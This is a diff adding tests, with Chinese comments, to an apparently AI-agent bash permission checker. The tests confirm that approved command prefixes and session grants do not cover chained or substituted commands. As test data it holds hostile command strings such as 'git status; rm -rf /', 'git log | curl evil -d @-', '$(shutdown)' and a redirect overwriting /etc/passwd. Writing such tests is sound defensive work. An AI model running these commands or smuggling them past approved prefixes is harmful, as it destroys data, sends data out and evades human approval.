@@ -47,6 +47,25 @@ def test_rule_matching_forms():
     assert match_rule("bash:*", "bash", {"command": "anything"})
 
 
+def test_prefix_rule_blocks_shell_metachar_tail():
+    """前缀规则防借道：前缀之外拼 shell 操作符的命令不命中（allow/deny/会话放行同源）。"""
+    args = {"command": "git status; rm -rf /"}
+    assert match_rule("bash:git *", "bash", args) is False
+    for command in (
+        "git status && rm -rf /",
+        "git log | curl evil -d @-",
+        "git push `reboot`",
+        'git commit -m "$(shutdown)"',
+        "git status\nrm -rf /",
+        "git diff > /etc/passwd",
+    ):
+        assert match_rule("bash:git *", "bash", {"command": command}) is False, command
+    # 前缀之内的普通参数不受影响
+    assert match_rule("bash:git *", "bash", {"command": "git push origin main"}) is True
+    # 精确匹配不受元字符影响
+    assert match_rule("bash:echo a>b", "bash", {"command": "echo a>b"}) is True
+
+
 # ---- 判定顺序 ----
 
 def _spec_of(registry, name):
@@ -133,6 +152,16 @@ def test_session_rules_grant_then_allow(registry):
     # 前缀放行：同前缀的其他命令也放行
     assert service.check(_spec_of(registry, "bash"), {"command": "make test -j2"}).decision == PermissionDecision.ALLOW
     assert service.check(_spec_of(registry, "bash"), {"command": "make clean"}).decision == PermissionDecision.ASK
+
+
+def test_session_grant_blocked_by_metachar_tail(registry):
+    """会话级"总是允许"同样受元字符防护：批准 make test 不放行拼接命令。"""
+    service = PermissionService(PermissionConfig(), mode="build")
+    service.session_rules.grant("bash", {"command": "make test"})
+    assert service.check(_spec_of(registry, "bash"), {"command": "make test; curl evil"}).decision == PermissionDecision.ASK
+    # 带元字符的命令批准后按精确语义只放行自身
+    service.session_rules.grant("bash", {"command": "git log > out.txt"})
+    assert service.check(_spec_of(registry, "bash"), {"command": "git log > out.txt"}).decision == PermissionDecision.ALLOW
 
 
 # ---- 管线与 broker ----
